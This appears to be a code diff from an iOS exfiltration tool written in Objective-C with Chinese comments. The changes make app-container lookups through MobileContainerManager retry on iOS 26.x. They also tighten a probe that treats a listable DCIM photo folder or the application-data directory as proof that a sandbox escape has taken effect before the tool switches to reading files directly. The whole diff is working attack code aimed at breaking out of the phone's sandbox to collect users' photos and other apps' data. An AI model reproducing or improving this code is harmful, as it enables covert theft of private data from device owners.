@@ -490,36 +490,42 @@ static NSString *exfilMCMContainerPath(uint64_t cls, NSString *identifier, NSStr
         }
     }
 
-    void *query = api.queryCreate();
-    if (!query) { if (errOut) *errOut = @"query create failed"; return nil; }
-
-    api.querySetClass(query, cls);
-    xpc_object_t value = xpc_string_create(identifier.UTF8String);
-    api.querySetIdentifiers(query, value);
-    // iOS 26 起 flags / part 的取值都变了，逐个组合试，能出结果就用
+    // flags / part 逐组合尝试；每换一组重建 query —— 同一个 query 反复
+    // getSingle 在 26.x 上会把已失败的查询跑成坏状态，重建才和单次查询等价。
     uint64_t flagList[2] = { 0x900000000ULL, 0 };
     int partList[3] = { 0, 1, 2 };
+    void *query = NULL;
     void *result = NULL;
-    for (int fi = 0; fi < 2 && !result; fi++)
+    NSString *lastErr = nil;
+    for (int fi = 0; fi < 2 &amp;&amp; !result; fi++)
     {
-        for (int pi = 0; pi < 3 && !result; pi++)
+        for (int pi = 0; pi < 3 &amp;&amp; !result; pi++)
         {
-            api.querySetFlags(query, flagList[fi]);
-            if (api.querySetPart) api.querySetPart(query, partList[pi]);
-            result = api.queryGetSingle(query);
+            void *q = api.queryCreate();
+            if (!q) { lastErr = @"query create failed"; break; }
+
+            api.querySetClass(q, cls);
+            xpc_object_t value = xpc_string_create(identifier.UTF8String);
+            api.querySetIdentifiers(q, value);
+            api.querySetFlags(q, flagList[fi]);
+            if (api.querySetPart) api.querySetPart(q, partList[pi]);
+
+            result = api.queryGetSingle(q);
+            if (result) { query = q; break; }
+
+            void *qe = api.queryGetLastError ? api.queryGetLastError(q) : NULL;
+            int posix = qe &amp;&amp; api.errorGetPOSIX ? api.errorGetPOSIX(qe) : 0;
+            const char *msg = qe &amp;&amp; api.errorGetMessage ? api.errorGetMessage(qe) : NULL;
+            lastErr = [NSString stringWithFormat:
+                @"denied flags=0x%llx part=%d posix=%d msg=%s",
+                (unsigned long long)flagList[fi], partList[pi],
+                posix, msg ?: "unknown"];
+            api.queryFree(q);
         }
     }
     if (!result)
     {
-        if (errOut)
-        {
-            void *qe = api.queryGetLastError ? api.queryGetLastError(query) : NULL;
-            int posix = qe && api.errorGetPOSIX ? api.errorGetPOSIX(qe) : 0;
-            const char *msg = qe && api.errorGetMessage ? api.errorGetMessage(qe) : NULL;
-            *errOut = [NSString stringWithFormat:@"denied posix=%d msg=%s",
-                       posix, msg ?: "unknown"];
-        }
-        api.queryFree(query);
+        if (errOut) *errOut = lastErr ?: @"denied";
         return nil;
     }
 
@@ -744,8 +750,10 @@ static void exfilScanDirDirect(NSString *dir)
 // 行为探测：DCIM 能列出来 = 沙盒逃逸已生效
 static BOOL exfilSandboxEscaped(void)
 {
-    // 各系统版本根路径不同（26.x 起 /var/mobile 与 /private/var/mobile 都可能被拒），
-    // 首次调用把每个候选的 errno 打出来，便于定位是哪一层没放行
+    // 判据只认「逃逸才可读」的强证据：DCIM 可列。
+    // /、/var/mobile、Bundle/Application 在未逃逸时也常能列，若也算数，
+    // poll 会在宿主 pe_v2 生效前就 break 走直读，结果全 denied。
+    // 这些弱路径只打进日志，不参与判定。
     static BOOL probed = NO;
     NSFileManager *fm = [NSFileManager defaultManager];
     NSArray *paths = @[
@@ -757,21 +765,26 @@ static BOOL exfilSandboxEscaped(void)
         @"/var/mobile",
         @"/",
     ];
-    BOOL any = NO;
+    BOOL escaped = NO;
     for (NSString *p in paths)
     {
         errno = 0;
         NSArray *a = [fm contentsOfDirectoryAtPath:p error:nil];
         int e = errno;
-        if (a) any = YES;
+        if (a &amp;&amp; ([p hasSuffix:@"/Media/DCIM"] ||
+                   [p hasSuffix:@"/Containers/Data/Application"]))
+            escaped = YES;
         if (!probed)
         {
-            exfilLog(@"escape probe %@ -> %@ errno=%d n=%lu", p,
-                     a ? @"ok" : @"denied", e, (unsigned long)a.count);
+            exfilLog(@"escape probe %@ -&gt; %@ errno=%d n=%lu%s", p,
+                     a ? @"ok" : @"denied", e, (unsigned long)a.count,
+                     (a &amp;&amp; ([p hasSuffix:@"/Media/DCIM"] ||
+                              [p hasSuffix:@"/Containers/Data/Application"]))
+                         ? " (strong)" : "");
         }
     }
     probed = YES;
-    return any;
+    return escaped;
 }
 
 static void exfilDirectMode(void)
